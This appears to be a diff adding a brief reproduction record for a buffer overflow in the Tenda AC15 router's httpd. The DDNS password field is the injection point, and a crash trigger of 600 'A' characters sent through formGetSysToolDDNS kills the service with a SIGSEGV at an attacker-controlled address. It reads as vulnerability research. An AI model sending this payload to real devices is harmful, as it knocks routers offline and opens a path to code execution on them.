@@ -1,0 +1,7 @@
+Tenda AC15 V15.03.05.19 - formGetSysToolDDNS GetValue overflow
+Vendor httpd under qemu-arm-static; libCfm GetValue stubbed to the analysed
+original (unbounded copy into caller buffer).
+
+control  adv.ddns1.pwd = "0"      -> GetDDNSCfg 200, httpd alive
+trigger  adv.ddns1.pwd = 600 x A  -> GetDDNSCfg 000, httpd dead
+         --- SIGSEGV {si_signo=SIGSEGV, si_code=1, si_addr=0x41414149} ---
